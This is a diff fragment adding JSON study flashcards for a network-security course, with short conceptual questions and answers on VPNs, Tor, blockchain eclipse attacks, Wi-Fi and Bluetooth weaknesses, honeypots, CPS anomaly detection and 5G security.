+    "a": "RPKI: signed binding of prefix → authorised origin AS (stops prefix hijack). BGPsec: each AS signs the path incl. next AS (path integrity)."
+   },
+   {
+    "q": "Why BGPsec helps little in partial deployment?",
+    "a": "Legacy ASes break signature chains; next-AS attacks via legacy neighbours go through (Lychev et al.)."
+   },
+   {
+    "q": "Three limits of today's Internet (SCION's motivation)?",
+    "a": "Little path control (destination none), no routing isolation, global path visibility → huge tables."
+   },
+   {
+    "q": "SCION wish list?",
+    "a": "Isolation, balanced path control, explicit trust."
+   },
+   {
+    "q": "What is a PCB?",
+    "a": "Path Construction Beacon from the TD core; each AD adds interfaces, an opaque field (ingress/egress + MAC with its own secret), expiry and a signature."
+   },
+   {
+    "q": "How does SCION forward without tables?",
+    "a": "Packets carry the joined path's opaque fields; each AD checks its MAC and forwards ingress→egress internally."
+   }
+  ]
+ },
+ "l15": {
+  "title": "L15 · VPN & Anti-censorship",
+  "cards": [
+   {
+    "q": "VPN guarantees?",
+    "a": "User authenticated, content protected, integrity preserved."
+   },
+   {
+    "q": "SSH tunnel vs VPN?",
+    "a": "SSH built on TCP (per-port); VPN creates IP tunnels protecting whole packets incl. IP headers."
+   },
+   {
+    "q": "TLS/SSL tunnelling vs IPsec tunnelling?",
+    "a": "TLS: app-level, IP packet inside TCP/UDP payload protected by TLS (OpenVPN). IPsec: kernel, tunnel mode wraps packet in a new IP packet."
+   },
+   {
+    "q": "TUN vs TAP?",
+    "a": "TUN: layer 3 (IP). TAP: layer 2 (Ethernet; non-IP, VM adapters). Both deliver packets to a user-space program."
+   },
+   {
+    "q": "How are packets steered into the tunnel?",
+    "a": "Routing: ip route add 10.0.8.0/24 dev tun0; other traffic uses the normal interface."
+   },
+   {
+    "q": "IPsec's three protocols?",
+    "a": "IKE (auth + keys via STS DH), AH (integrity incl. immutable IP header), ESP (confidentiality, optional integrity)."
+   },
+   {
+    "q": "STS protocol?",
+    "a": "DH exchange with each side's signature over both DH values, encrypted under k = g^ab, plus certificates. Prevents DH MITM."
+   },
+   {
+    "q": "Security Association contents and identifier?",
+    "a": "Keys/algorithms for ESP/AH, lifetime, sequence number. Identified by SPI + destination IP + protocol."
+   },
+   {
+    "q": "Transport vs tunnel mode?",
+    "a": "Transport: protects upper layers, original header kept. Tunnel: whole original packet protected, new outer IP header."
+   },
+   {
+    "q": "ESP + AH order?",
+    "a": "ESP first, then AH."
+   },
+   {
+    "q": "Desired anti-censorship properties?",
+    "a": "Unobservability, unblockability, plausible deniability, deployment feasibility, scalability."
+   },
+   {
+    "q": "Why do VPNs and Tor bridges fail against censors?",
+    "a": "Censors can enumerate and block them."
+   },
+   {
+    "q": "Parrot systems idea?",
+    "a": "Imitate a popular protocol (SkypeMorph, StegoTorus, CensorSpoofer): unobservable, and blocking causes collateral damage."
+   },
+   {
+    "q": "Why did SkypeMorph fail?",
+    "a": "No TCP control channel reacting to bandwidth change; doesn't react to loss/reorder like Skype."
+   },
+   {
+    "q": "StegoTorus weakness?",
+    "a": "Dependencies between links: drop on one connection, the others slow down."
+   },
+   {
+    "q": "FreeWave and its weakness?",
+    "a": "IP over real VoIP via modem audio. Detected by differential error tolerance (small loss kills data) and packet-length distribution."
+   }
+  ]
+ },
+ "l16": {
+  "title": "L16 · Anonymous Communication",
+  "cards": [
+   {
+    "q": "Define anonymity.",
+    "a": "Not identifiable within a set of subjects (anonymity set); unlinkability of action and identity."
+   },
+   {
+    "q": "Why doesn't encryption give anonymity?",
+    "a": "It hides payload, not routing info (IP headers)."
+   },
+   {
+    "q": "Two concerns with an anonymising proxy?",
+    "a": "Must trust the proxy; traffic analysis correlating timing/size on both sides."
+   },
+   {
+    "q": "What does a Chaum mix hide?",
+    "a": "The link between incoming and outgoing messages (attacker sees all senders and receivers)."
+   },
+   {
+    "q": "Why random values r in mix messages?",
+    "a": "So outputs can't be re-encrypted by an observer and matched to inputs."
+   },
+   {
+    "q": "Mix cascade guarantee?",
+    "a": "Anonymity holds if at least one mix is honest."
+   },
+   {
+    "q": "Onion routing: what does each router learn?",
+    "a": "Only the previous and next hop."
+   },
+   {
+    "q": "Drawback of basic mixnets/onion routing?",
+    "a": "Public-key ops per hop and batching → high latency; OK for email, not web."
+   },
+   {
+    "q": "How does Tor set up keys?",
+    "a": "Telescoping circuit: DH with each relay one hop at a time; unilateral authentication; then symmetric keys only."
+   },
+   {
+    "q": "Tor directory servers?",
+    "a": "Nine servers list relays and keys; control joining (Sybil resistance); a potential attack target."
+   },
+   {
+    "q": "Hidden service flow?",
+    "a": "Bob picks introduction points, publishes to directory; Alice picks a rendezvous point, tells Bob via an introduction point; both meet at the RP."
+   },
+   {
+    "q": "Traffic correlation vs confirmation?",
+    "a": "Correlation: passively match flows at entry and exit. Confirmation: actively mark a flow and detect it."
+   },
+   {
+    "q": "Intersection attack?",
+    "a": "Intersect the sets of users online at each time a pseudonym posts."
+   },
+   {
+    "q": "RAPTOR?",
+    "a": "AS-level adversary on both ends, or BGP hijack of guard/destination prefix, to correlate traffic."
+   },
+   {
+    "q": "Malicious exit node honeypot result?",
+    "a": "2015: fake HTTP Bitcoin wallet logins via 1,400 exits; 16 exits tried the credentials within a month."
+   },
+   {
+    "q": "Tor non-goals?",
+    "a": "Side channels, global traffic analysis, directory compromise, malicious relays, hiding Tor use, small anonymity sets."
+   }
+  ]
+ },
+ "l17": {
+  "title": "L17 · Blockchain Security",
+  "cards": [
+   {
+    "q": "Cryptocurrency's three ingredients?",
+    "a": "Digital currency, cryptography (ownership, no double-spend), decentralisation (no central authority, global database)."
+   },
+   {
+    "q": "What links blocks?",
+    "a": "Each header holds the previous header's hash and the Merkle root of its transactions."
+   },
+   {
+    "q": "Bitcoin consensus rule for forks?",
+    "a": "Only one block per height; longest chain wins."
+   },
+   {
+    "q": "Why does network security matter for blockchains?",
+    "a": "Consensus and transactions rely on the P2P layer: a split network forks the chain; censoring miners drop transactions."
+   },
+   {
+    "q": "Selfish mining?",
+    "a": "Withholding newly mined blocks to gain an advantage on the next block."
+   },
+   {
+    "q": "Motivations for partitioning?",
+    "a": "Double spending against an isolated merchant; 51 % attack with <50 % power (40 % beats two 30 % halves); censorship, selfish mining."
+   },
+   {
+    "q": "Bitcoin connection limits?",
+    "a": "8 outgoing (from addrman), up to 117 incoming."
+   },
+   {
+    "q": "addrman tables?",
+    "a": "New (heard via ADDR) and Tried (peered); bucket by /16; full bucket → evict oldest of 4 random."
+   },
+   {
+    "q": "Eclipse threat model?",
+    "a": "Botnet ~3,000 IPs; Bitcoin ≤0.9.3; victim with public IP."
+   },
+   {
+    "q": "Eclipse steps?",
+    "a": "Fill Tried (connect), fill New (ADDR flood), victim restarts, occupy 117 incoming, outgoing picks attacker IPs."
+   },
+   {
+    "q": "Eclipse vulnerabilities?",
+    "a": "Selection bias (fresh timestamps), try-try-again, eviction bias."
+   },
+   {
+    "q": "Eclipse countermeasures?",
+    "a": "Random eviction, test-before-evict, feeler connections, 4× larger tables, no direct Tried insertion."
+   },
+   {
+    "q": "Bitcoin hijacking?",
+    "a": "AS hijacks more specific prefixes (/24) to sit between two halves and drop traffic. <100 prefixes isolate up to 47 % mining power; quickly detected."
+   },
+   {
+    "q": "Shadow IPs (Erebus)?",
+    "a": "Valid IPs whose route from the victim passes through the attacker AS; attacker spoofs connections for them."
+   },
+   {
+    "q": "Erebus timeline and rate?",
+    "a": "≈520 bit/s (2 IP/s) for 5–6 weeks; all 8 outgoing connections after ~40 days."
+   },
+   {
+    "q": "Who can launch Erebus?",
+    "a": "Tier-1 ISPs (any node), large Tier-2 like SingTel (most nodes), nation states."
+   },
+   {
+    "q": "Why is Erebus hard to mitigate?",
+    "a": "It exploits no bug, only normal Internet routing; no visible BGP anomaly."
+   }
+  ]
+ },
+ "l18": {
+  "title": "L18 · Wireless Security",
+  "cards": [
+   {
+    "q": "Infrastructure vs peer-to-peer Wi-Fi?",
+    "a": "Clients ↔ access point ↔ wired LAN (common) vs peers connecting directly (ad hoc)."
+   },
+   {
+    "q": "SSID spoofing / evil twin?",
+    "a": "SSIDs aren't signed; a rogue AP with the ISP's SSID and copycat login page captures credentials (auto-connect helps)."
+   },
+   {
+    "q": "Wardriving?",
+    "a": "Driving around to find WLANs with scanner, antenna, monitor-mode card, GPS."
+   },
+   {
+    "q": "WEP goals?",
+    "a": "Confidentiality, data integrity, access control."
+   },
+   {
+    "q": "WEP encryption?",
+    "a": "C = RC4(IV ‖ K) ⊕ (M ‖ CRC(M)); IV 24 bits in clear; key 40 or 104 bits."
+   },
+   {
+    "q": "WEP weaknesses (5 areas)?",
+    "a": "RC4 bias; IV reuse + known plaintext; linear keyless CRC; tiny IV space + one shared static key; weak auth (SSID, MAC filtering)."
+   },
+   {
+    "q": "Why do WEP IVs repeat?",
+    "a": "Fixed IV=0 on some cards, reset on power-up, 24-bit wrap (<12 h at 5 Mbps), birthday repeat after ~5,000 random IVs."
+   },
+   {
+    "q": "Known-plaintext decryption with repeated IV?",
+    "a": "RC4(X) ⊕ X ⊕ RC4(Y) = Y: keystream from a known packet decrypts the other."
+   },
+   {
+    "q": "CRC linearity attack?",
+    "a": "C' = C ⊕ (Δ, c(Δ)) decrypts to (M ⊕ Δ, c(M ⊕ Δ)); passes the CRC check."
+   },
+   {
+    "q": "Slow vs fast WEP cracking?",
+    "a": "Slow: sniff 200K–800K packets (hours/days). Fast: replay ARP requests (+ de-auth) to generate IVs quickly (minutes)."
+   },
+   {
+    "q": "WPA improvements?",
+    "a": "128-bit key, 48-bit IV, user auth, dynamic keys, cryptographic integrity, frame counter vs replay."
+   },
+   {
+    "q": "WPA2 / CCMP?",
+    "a": "AES; 64-bit MIC over header + payload, then encrypt payload + MIC."
+   },
+   {
+    "q": "KRACK?",
+    "a": "Manipulate/replay WPA2 4-way handshake messages so the victim reinstalls an in-use key, resetting nonces → eavesdrop, inject, MITM."
+   },
+   {
+    "q": "WPA3 features?",
+    "a": "KRACK countermeasure, SAE password-authenticated key exchange, OWE for open Wi-Fi, DPP for display-less devices, 192-bit suite."
+   },
+   {
+    "q": "Limit of WEP/WPA/WPA2?",
+    "a": "Protect only up to the AP; use TLS/SSH/VPN/PGP end-to-end."
+   },
+   {
+    "q": "KNOB attack?",
+    "a": "MITM rewrites Bluetooth BR/EDR key-size proposal to 1 byte; both accept; brute-force 256 keys. Fix: ≥7-byte keys."
+   },
+   {
+    "q": "Why did KNOB work?",
+    "a": "Key-size negotiation unauthenticated, spec allowed 1 byte; invisible; all 14 chips vulnerable."
+   }
+  ]
+ },
+ "g1": {
+  "title": "Guest · CPS Anomaly Detection",
+  "cards": [
+   {
+    "q": "Oldsmar 2021?",
+    "a": "Remote access used to raise sodium hydroxide in drinking water to 11,100 ppm."
+   },
+   {
+    "q": "IT vs OT downtime tolerance?",
+    "a": "IT: hours. OT (plant floor): none."
+   },
+   {
+    "q": "Change Healthcare 2024 lesson?",
+    "a": "Citrix access without MFA; $2.87 B cost."
+   },
+   {
+    "q": "iTrust testbeds?",
+    "a": "SWaT (water treatment), WaDi (water distribution), EPIC (electric power), IoT."
+   },
+   {
+    "q": "Decode LIT101.Pv.",
+    "a": "Level transmitter, stage 1, device 01, process value."
+   },
+   {
+    "q": "Design-centric vs data-centric detection?",
+    "a": "Design: invariants from plant design/physics (DAD; LLM reads design). Data: learn behaviour from data, flag deviations (AICrit; deep learning)."
+   },
+   {
+    "q": "What is an invariant?",
+    "a": "if C1(S) then C2(S): a condition always true, or true in a given state, under normal operation; C1 is the guard."
+   },
+   {
+    "q": "State entanglement steps?",
+    "a": "List components → state spaces → joint space Vi × Vj → split into expected/prohibited by physics → invariants and alert rules."
+   },
+   {
+    "q": "FIT101/MV101 invariant and alert?",
+    "a": "if FIT101 == No flow then MV101 == Close; alert if Flow and Close."
+   },
+   {
+    "q": "AICrit dependencies?",
+    "a": "Spatial (other components), temporal (own past), spatio-temporal (both)."
+   },
+   {
+    "q": "AICrit pipeline?",
+    "a": "Past window → learned model → x̂(t); residue e(t) = x(t) − x̂(t); alert if outside UCL/LCL."
+   },
+   {
+    "q": "Attack types in the demo?",
+    "a": "Min-max, surge, bias, geometric."
+   }
+  ]
+ },
+ "g2": {
+  "title": "Guest · Honeypots",
+  "cards": [
+   {
+    "q": "What is a honeypot?",
+    "a": "A deliberately exposed, instrumented, isolated decoy that serves observation; any contact is worth inspecting."
+   },
+   {
+    "q": "Honeypot cycle?",
+    "a": "Attract → engage → record → improve."
+   },
+   {
+    "q": "Three kinds of honeypot evidence?",
+    "a": "Network (connections, ports, traffic); authentication/host (logins, commands, files, processes); malware artefacts and central logs."
+   },
+   {
+    "q": "Four payoffs?",
+    "a": "Early warning, threat research, deception, training."
+   },
+   {
+    "q": "Four independent design dimensions?",
+    "a": "Interaction (low/high), implementation (real/virtual/hybrid), role (server/client), purpose (research/production)."
+   },
+   {
+    "q": "Low vs high interaction?",
+    "a": "Low: simulated banner, shallow, cheap, easy containment. High: real shell/files, deep evidence, costly, hard containment."
+   },
+   {
+    "q": "Server vs client honeypot?",
+    "a": "Server: exposes services and waits. Client: visits potentially malicious services."
+   },
+   {
+    "q": "Three placements?",
+    "a": "Internet-facing perimeter, enterprise DMZ, internal deception (lateral movement)."
+   },
+   {
+    "q": "Five containment rules?",
+    "a": "Isolate, block egress, log off-box, reset, govern."
+   },
+   {
+    "q": "SUTD VPN-forwarded IoT honeypot numbers?",
+    "a": "11 real devices, 40 public IPs, Apr 2017–Nov 2018; 12.57 M SSH failures vs 84 successes."
+   },
+   {
+    "q": "ATLAS findings?",
+    "a": "859 malware binaries; 65 % earlier than or absent from VirusTotal; 17 in novel clusters."
+   },
+   {
+    "q": "MiniCPS's three simulations?",
+    "a": "Emulated network, PLC/HMI logic, physical water-treatment process."
+   },
+   {
+    "q": "Honeypot lessons learned?",
+    "a": "Crash recovery, side channels (secure host), data integrity (off-box logs), physical safety (no live process access)."
+   }
+  ]
+ },
+ "g3": {
+  "title": "Guest · 5G Security",
+  "cards": [
+   {
+    "q": "Three 5G scenarios?",
+    "a": "eMBB (broadband), URLLC (low latency, via edge computing), mMTC (massive IoT). Slicing serves all."
+   },
+   {
+    "q": "mmWave trade-off?",
+    "a": "24–40 GHz: more capacity, 100–300 m range, easily blocked."
+   },
+   {
+    "q": "What is GTP-U and the TEID?",
+    "a": "User-plane tunnel gNB↔UPF (N3); TEID identifies the user/session. Almost no authentication."
+   },
+   {
+    "q": "5G-AKA essentials?",
+    "a": "Long-term K in USIM and home network; challenge-response both ways (mutual auth mandatory); derive session keys."
+   },
+   {
+    "q": "SUPI vs SUCI?",
+    "a": "SUPI: permanent ID (IMSI). SUCI: SUPI encrypted with the home network's public key."
+   },
+   {
+    "q": "Why do IMSI catchers survive 5G?",
+    "a": "Non-Standalone deployments (4G core), null scheme allowed, downgrade to 2G/3G/4G."
+   },
+   {
+    "q": "ToRPEDO vs PIERCER?",
+    "a": "ToRPEDO: paging timing derived from permanent ID leaks identity. PIERCER: core puts permanent ID in paging message."
+   },
+   {
+    "q": "Location privacy status?",
+    "a": "Still open: paging must broadcast something; only degrees of difficulty."
+   },
+   {
+    "q": "Baseband security root cause and tool?",
+    "a": "Complexity, rarely updated; 5GBaseChecker finds state-machine logic flaws."
+   },
+   {
+    "q": "'Invade the Walled Garden' numbers?",
+    "a": "~749K GTP hosts exposed, 1,176 providers, 162 countries, 38 misusable message types."
+   },
+   {
+    "q": "Control-plane mitigations?",
+    "a": "Mutual TLS between NFs, OAuth 2.0 tokens from NRF, access control, monitoring, zero trust."
+   },
+   {
+    "q": "User-plane mitigations?",
+    "a": "IPsec on N3 (optional, often off), GTP-aware firewalls, GTP never Internet-reachable."
+   },
+   {
+    "q": "Three cross-slice threats?",
+    "a": "Resource abuse, information leakage, path bridging."
+   },
+   {
+    "q": "CCS 2025 slicing attack?",
+    "a": "Phone + SIM sends nested GTP-U; UPF strips outer header and forwards inner packet into the core. Fix: inner-header validation."
+   }
+  ]
+ }
+}
